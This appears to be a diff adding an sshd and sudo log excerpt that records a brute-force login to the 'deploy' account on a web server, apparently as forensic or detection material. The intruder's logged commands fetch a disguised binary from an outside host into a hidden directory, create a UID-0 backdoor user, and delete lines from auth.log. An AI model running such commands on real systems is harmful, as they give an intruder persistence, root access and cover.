@@ -1,0 +1,45 @@
+2026-11-27T03:11:02.004Z web-01 sshd[20410]: Server listening on 0.0.0.0 port 22.
+2026-11-27T03:12:44.881Z web-01 sshd[20455]: Accepted publickey for deploy from 10.8.0.14 port 51122 ssh2: ED25519 SHA256:q5s0...legit
+2026-11-27T03:12:44.902Z web-01 systemd-logind[640]: New session 8801 of user deploy.
+2026-11-27T03:12:51.337Z web-01 sudo[20470]:   deploy : TTY=pts/0 ; PWD=/srv/app ; USER=root ; COMMAND=/usr/bin/systemctl status app
+2026-11-27T03:13:10.551Z web-01 sshd[20455]: Received disconnect from 10.8.0.14 port 51122:11: disconnected by user
+2026-11-27T04:47:19.206Z web-01 sshd[21002]: Failed password for invalid user admin from 203.0.113.47 port 54122 ssh2
+2026-11-27T04:47:19.642Z web-01 sshd[21002]: Connection closed by invalid user admin 203.0.113.47 port 54122 [preauth]
+2026-11-27T04:47:20.918Z web-01 sshd[21004]: Failed password for invalid user administrator from 203.0.113.47 port 54140 ssh2
+2026-11-27T04:47:22.330Z web-01 sshd[21006]: Failed password for invalid user test from 203.0.113.47 port 54158 ssh2
+2026-11-27T04:47:23.774Z web-01 sshd[21008]: Failed password for invalid user oracle from 203.0.113.47 port 54172 ssh2
+2026-11-27T04:47:25.101Z web-01 sshd[21010]: Failed password for invalid user postgres from 203.0.113.47 port 54190 ssh2
+2026-11-27T04:47:26.588Z web-01 sshd[21012]: Failed password for invalid user ubuntu from 203.0.113.47 port 54208 ssh2
+2026-11-27T04:47:28.004Z web-01 sshd[21014]: Failed password for invalid user git from 203.0.113.47 port 54226 ssh2
+2026-11-27T04:47:29.449Z web-01 sshd[21016]: Failed password for invalid user jenkins from 203.0.113.47 port 54244 ssh2
+2026-11-27T04:47:30.902Z web-01 sshd[21018]: Failed password for invalid user www-data from 203.0.113.47 port 54262 ssh2
+2026-11-27T04:47:32.377Z web-01 sshd[21020]: Failed password for root from 203.0.113.47 port 54280 ssh2
+2026-11-27T04:47:33.810Z web-01 sshd[21022]: Failed password for root from 203.0.113.47 port 54298 ssh2
+2026-11-27T04:47:35.244Z web-01 sshd[21024]: Failed password for root from 203.0.113.47 port 54316 ssh2
+2026-11-27T04:47:36.690Z web-01 sshd[21026]: Failed password for invalid user deploy from 203.0.113.47 port 54334 ssh2
+2026-11-27T04:47:38.115Z web-01 sshd[21028]: Failed password for invalid user ftpuser from 203.0.113.47 port 54352 ssh2
+2026-11-27T04:47:39.560Z web-01 sshd[21030]: Failed password for invalid user mysql from 203.0.113.47 port 54370 ssh2
+2026-11-27T04:47:41.004Z web-01 sshd[21032]: Failed password for invalid user user from 203.0.113.47 port 54388 ssh2
+2026-11-27T04:47:42.448Z web-01 sshd[21034]: Failed password for invalid user guest from 203.0.113.47 port 54406 ssh2
+2026-11-27T04:47:43.901Z web-01 sshd[21036]: Failed password for invalid user support from 203.0.113.47 port 54424 ssh2
+2026-11-27T04:47:45.360Z web-01 sshd[21038]: Failed password for invalid user info from 203.0.113.47 port 54442 ssh2
+2026-11-27T04:47:46.804Z web-01 sshd[21040]: Failed password for invalid user operator from 203.0.113.47 port 54460 ssh2
+2026-11-27T04:47:48.233Z web-01 sshd[21042]: Failed password for invalid user admin from 203.0.113.47 port 54478 ssh2
+2026-11-27T04:47:49.677Z web-01 sshd[21044]: Failed password for invalid user demo from 203.0.113.47 port 54496 ssh2
+2026-11-27T04:47:51.120Z web-01 sshd[21046]: Failed password for deploy from 203.0.113.47 port 54514 ssh2
+2026-11-27T04:47:52.566Z web-01 sshd[21048]: Failed password for deploy from 203.0.113.47 port 54532 ssh2
+2026-11-27T04:47:54.009Z web-01 sshd[21050]: Failed password for deploy from 203.0.113.47 port 54550 ssh2
+2026-11-27T04:47:55.461Z web-01 sshd[21052]: Failed password for deploy from 203.0.113.47 port 54568 ssh2
+2026-11-27T04:47:56.902Z web-01 sshd[21054]: Failed password for deploy from 203.0.113.47 port 54586 ssh2
+2026-11-27T04:47:58.344Z web-01 sshd[21056]: Accepted password for deploy from 203.0.113.47 port 54604 ssh2
+2026-11-27T04:47:58.361Z web-01 systemd-logind[640]: New session 8914 of user deploy.
+2026-11-27T04:47:58.370Z web-01 sshd[21056]: pam_unix(sshd:session): session opened for user deploy(uid=1002) by (uid=0)
+2026-11-27T04:48:11.882Z web-01 sudo[21071]:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/id
+2026-11-27T04:48:12.004Z web-01 sudo[21071]: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1002)
+2026-11-27T04:48:29.550Z web-01 sudo[21079]:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.9/x/kworker -O /tmp/.cache/kworker
+2026-11-27T04:48:35.118Z web-01 sudo[21086]:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/chmod +x /tmp/.cache/kworker
+2026-11-27T04:48:41.260Z web-01 sudo[21090]:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/useradd -o -u 0 -g 0 -M sysupd
+2026-11-27T04:48:49.771Z web-01 sudo[21095]:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/sed -i /203.0.113.47/d /var/log/auth.log
+2026-11-27T04:49:02.330Z web-01 sshd[21056]: Received disconnect from 203.0.113.47 port 54604:11: Bye Bye [preauth]
+2026-11-27T05:01:18.447Z web-01 sshd[21140]: Accepted publickey for deploy from 10.8.0.14 port 51680 ssh2: ED25519 SHA256:q5s0...legit
+2026-11-27T05:01:18.470Z web-01 systemd-logind[640]: New session 8920 of user deploy.
